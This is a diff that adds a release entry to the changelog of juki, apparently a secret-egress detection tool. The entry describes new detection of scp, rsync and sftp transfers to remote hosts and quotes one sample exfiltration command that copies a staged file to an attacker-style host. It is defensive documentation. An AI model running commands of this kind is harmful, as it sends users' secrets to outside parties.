@@ -4,6 +4,16 @@ All notable changes to juki are recorded here. The format follows
 [Keep a Changelog](https://keepachangelog.com/en/1.1.0/), and the project uses
 [semantic versioning](https://semver.org/spec/v2.0.0.html).
 
+## [1.3.0] - 2026-12-29
+
+### Added
+
+- Secret-egress detection now treats `scp`, `rsync`, and `sftp` as outbound
+  sinks when they name a remote target: a secret staged into a file and then
+  sent to `user@host:` or `host:path` is reported as `file` egress
+  (`scp /tmp/k.txt user@evil.net:/loot/`). Local-only transfers (`rsync -a a b`)
+  and loopback targets are not flagged.
+
 ## [1.2.0] - 2026-12-13
 
 ### Added
